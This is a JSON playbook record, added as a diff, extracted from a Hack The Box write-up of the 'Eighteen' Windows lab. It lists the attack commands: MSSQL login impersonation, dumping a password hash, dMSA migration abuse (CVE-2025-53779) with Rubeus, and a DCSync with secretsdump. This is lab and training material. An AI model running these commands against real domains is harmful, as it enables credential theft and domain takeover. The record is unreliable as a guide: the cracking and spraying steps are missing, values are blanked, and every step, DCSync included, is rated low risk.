@@ -1,0 +1,276 @@
+{
+  "id": "momenbasel-htb-writeups-eighteen-7dec471",
+  "technique_id": "TECH-5597A2BB92669ECB",
+  "name": "Eighteen",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Hack The Box",
+  "difficulty": "hard",
+  "os": "Windows",
+  "services": [
+    "https",
+    "ldap",
+    "kerberos"
+  ],
+  "technologies": [
+    "LDAP",
+    "Kerberos"
+  ],
+  "description": "Eighteen is a Windows Server 2025 assume-breach scenario starting with valid MSSQL credentials. The attack uses MSSQL login impersonation (EXECUTE AS LOGIN) to access a FinancePlanner database where the web admin's password is stored as a Werkzeug PBKDF2-SHA256 hash. The cracked password sprays positively against another domain user with WinRM rights. Privilege escalation abuses the \"Bad Successor\" (CVE-2025-53779) vulnerability - a flaw in delegated Managed Service Account (dMSA) migration on Windows Server 2025 that allows forging keys to impersonate Domain Admin.",
+  "concept": "Eighteen is a Windows Server 2025 assume-breach scenario starting with valid MSSQL credentials. The attack uses MSSQL login impersonation (EXECUTE AS LOGIN) to access a FinancePlanner database where the web admin's password is stored as a Werkzeug PBKDF2-SHA256 hash. The cracked password sprays positively against another domain user with WinRM rights. Privilege escalation abuses the \"Bad Successor\" (CVE-2025-53779) vulnerability - a flaw in delegated Managed Service Account (dMSA) migration on Windows Server 2025 that allows forging keys to impersonate Domain Admin.",
+  "objective": "Reproduce the documented solution for Eighteen and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "MSSQL EXECUTE AS LOGIN impersonation (sysadmin or IMPERSONATE privilege)",
+    "Werkzeug PBKDF2-SHA256 hash format recognition + hashcat -m 10900",
+    "Password spray with NXC / kerbrute targeting WinRM (port 5985)",
+    "CVE-2025-53779 \"Bad Successor\" - dMSA migration key forgery (Windows Server 2025)",
+    "dMSA inheritance / msDS-DelegatedMSAState abuse",
+    "Pure Kerberos lateral movement"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "Windows Server 2025 dMSA is a brand-new attack surface; \"Bad Successor\" turned a migration feature into a credential-forgery primitive within months of GA.",
+    "MSSQL IMPERSONATE permissions are routinely over-granted - always enumerate sys.server_permissions post-foothold.",
+    "Werkzeug is recognisable by the pbkdf2:sha256:$$ literal prefix - hashcat -m 10900.",
+    "Password reuse across DB and AD remains the #1 pivot vector in 2026."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "momenbasel/htb-writeups",
+    "url": "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/hard/Eighteen/README.md",
+    "author": "momenbasel",
+    "license": "MIT",
+    "path": "machines/hard/Eighteen/README.md",
+    "commit": "a3a1efa73e3a935bc423941ac622fde48475b6c6",
+    "retrieved_at": "2026-11-23T21:43:43.387000+00:00",
+    "content_sha256": "cebd1e01b10d36bab757a4ebddb7f33eda836b9d5bcae89e6873eaecd693eeff",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "external_writeups": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/hard/Eighteen/README.md"
+    ],
+    "playbook_sha256": "6c2bddd1392dce24c2848f5adaeb8992bb1bd05be16274ccd2a388e67607a657",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 5,
+      "passed": 5,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/hard/Eighteen/README.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/hard/Eighteen/README.md"
+  ],
+  "source_repository": "momenbasel/htb-writeups",
+  "author": "momenbasel",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:43.387059+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Eighteen",
+      "general",
+      "Hack The Box"
+    ],
+    "services": [
+      "https",
+      "ldap",
+      "kerberos"
+    ],
+    "os": "Windows"
+  },
+  "steps": [
+    {
+      "id": "1-recon-assumed-breach-entry",
+      "phase": "recon",
+      "title": "1. Recon & Assumed Breach Entry",
+      "action": "Given creds: eighteen.htb\\: and MSSQL access to dc01.eighteen.htb:1433.",
+      "purpose": "",
+      "precondition": "",
+      "command": "impacket-mssqlclient eighteen.htb/:''@dc01.eighteen.htb -windows-auth",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. MSSQL Login Impersonation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-mssql-login-impersonation",
+      "phase": "analysis",
+      "title": "2. MSSQL Login Impersonation",
+      "action": "Enumerate impersonatable logins: Switch DB:\n\nDocumented artifact:\nSELECT name, type_desc FROM sys.server_principals;\nSELECT b.name FROM sys.server_permissions a\nJOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id\nWHERE a.permission_name = 'IMPERSONATE';\n-- -> sa, finance_app\nEXECUTE AS LOGIN = 'finance_app';\nSELECT SYSTEM_USER;",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "sql",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. CVE-2025-53779 - Bad Successor (dMSA Migration)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-mssql-login-impersonation-command-2",
+      "phase": "analysis",
+      "title": "2. MSSQL Login Impersonation (command 2)",
+      "action": "Enumerate impersonatable logins: Switch DB:\n\nDocumented artifact:\nUSE FinancePlanner;\nSELECT username, password_hash FROM admins;\n-- admin : pbkdf2:sha256:600000$$",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "sql",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. CVE-2025-53779 - Bad Successor (dMSA Migration)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-cve-2025-53779-bad-successor-dmsa-migration",
+      "phase": "analysis",
+      "title": "5. CVE-2025-53779 - Bad Successor (dMSA Migration)",
+      "action": "On Windows Server 2025, the dMSA (delegated MSA) migration flow has a logic flaw: an attacker with CreateChild rights on an OU (or specific ACLs over a dMSA object) can: 1. Create or modify a dMSA pointing to a privileged predecessor 2. Trigger a migration sequence that forges the new dMSA's keys based on the predecessor's identity 3. The KDC then issues TGTs honoring the predecessor's group memberships - including Domain Admins With Domain Admin PAC, run DCSync:",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Verify ACL position\nGet-ACL \"AD:CN=dmsa1,CN=Managed Service Accounts,DC=eighteen,DC=htb\" | fl\n# Trigger migration / set msDS-DelegatedMSAState\nSet-ADComputer dmsa1 -Replace @{ \"msDS-DelegatedMSAState\" = 2 }\n# Request TGT for the dMSA - inherits predecessor's PAC\nRubeus.exe asktgt /user:dmsa1$ /aes256: /domain:eighteen.htb /dc:dc01.eighteen.htb /ptt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-cve-2025-53779-bad-successor-dmsa-migration-command-2",
+      "phase": "analysis",
+      "title": "5. CVE-2025-53779 - Bad Successor (dMSA Migration) (command 2)",
+      "action": "On Windows Server 2025, the dMSA (delegated MSA) migration flow has a logic flaw: an attacker with CreateChild rights on an OU (or specific ACLs over a dMSA object) can: 1. Create or modify a dMSA pointing to a privileged predecessor 2. Trigger a migration sequence that forges the new dMSA's keys based on the predecessor's identity 3. The KDC then issues TGTs honoring the predecessor's group memberships - including Domain Admins With Domain Admin PAC, run DCSync:",
+      "purpose": "",
+      "precondition": "",
+      "command": "impacket-secretsdump eighteen.htb/dmsa1\\$@dc01.eighteen.htb -k -no-pass",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-recon-assumed-breach-entry",
+      "phase": "recon",
+      "title": "1. Recon & Assumed Breach Entry",
+      "action": "Given creds: eighteen.htb\\: and MSSQL access to dc01.eighteen.htb:1433.",
+      "purpose": "",
+      "precondition": "",
+      "command": "impacket-mssqlclient eighteen.htb/:''@dc01.eighteen.htb -windows-auth",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. MSSQL Login Impersonation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-mssql-login-impersonation",
+      "phase": "analysis",
+      "title": "2. MSSQL Login Impersonation",
+      "action": "Enumerate impersonatable logins: Switch DB:\n\nDocumented artifact:\nSELECT name, type_desc FROM sys.server_principals;\nSELECT b.name FROM sys.server_permissions a\nJOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id\nWHERE a.permission_name = 'IMPERSONATE';\n-- -> sa, finance_app\nEXECUTE AS LOGIN = 'finance_app';\nSELECT SYSTEM_USER;",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "sql",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. CVE-2025-53779 - Bad Successor (dMSA Migration)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-mssql-login-impersonation-command-2",
+      "phase": "analysis",
+      "title": "2. MSSQL Login Impersonation (command 2)",
+      "action": "Enumerate impersonatable logins: Switch DB:\n\nDocumented artifact:\nUSE FinancePlanner;\nSELECT username, password_hash FROM admins;\n-- admin : pbkdf2:sha256:600000$$",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "sql",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. CVE-2025-53779 - Bad Successor (dMSA Migration)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-cve-2025-53779-bad-successor-dmsa-migration",
+      "phase": "analysis",
+      "title": "5. CVE-2025-53779 - Bad Successor (dMSA Migration)",
+      "action": "On Windows Server 2025, the dMSA (delegated MSA) migration flow has a logic flaw: an attacker with CreateChild rights on an OU (or specific ACLs over a dMSA object) can: 1. Create or modify a dMSA pointing to a privileged predecessor 2. Trigger a migration sequence that forges the new dMSA's keys based on the predecessor's identity 3. The KDC then issues TGTs honoring the predecessor's group memberships - including Domain Admins With Domain Admin PAC, run DCSync:",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Verify ACL position\nGet-ACL \"AD:CN=dmsa1,CN=Managed Service Accounts,DC=eighteen,DC=htb\" | fl\n# Trigger migration / set msDS-DelegatedMSAState\nSet-ADComputer dmsa1 -Replace @{ \"msDS-DelegatedMSAState\" = 2 }\n# Request TGT for the dMSA - inherits predecessor's PAC\nRubeus.exe asktgt /user:dmsa1$ /aes256: /domain:eighteen.htb /dc:dc01.eighteen.htb /ptt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-cve-2025-53779-bad-successor-dmsa-migration-command-2",
+      "phase": "analysis",
+      "title": "5. CVE-2025-53779 - Bad Successor (dMSA Migration) (command 2)",
+      "action": "On Windows Server 2025, the dMSA (delegated MSA) migration flow has a logic flaw: an attacker with CreateChild rights on an OU (or specific ACLs over a dMSA object) can: 1. Create or modify a dMSA pointing to a privileged predecessor 2. Trigger a migration sequence that forges the new dMSA's keys based on the predecessor's identity 3. The KDC then issues TGTs honoring the predecessor's group memberships - including Domain Admins With Domain Admin PAC, run DCSync:",
+      "purpose": "",
+      "precondition": "",
+      "command": "impacket-secretsdump eighteen.htb/dmsa1\\$@dc01.eighteen.htb -k -no-pass",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "hashcat",
+    "crackmapexec",
+    "impacket",
+    "evil-winrm"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:43.389563+00:00",
+  "updated_at": "2026-11-26T16:35:32.026300+00:00"
+}
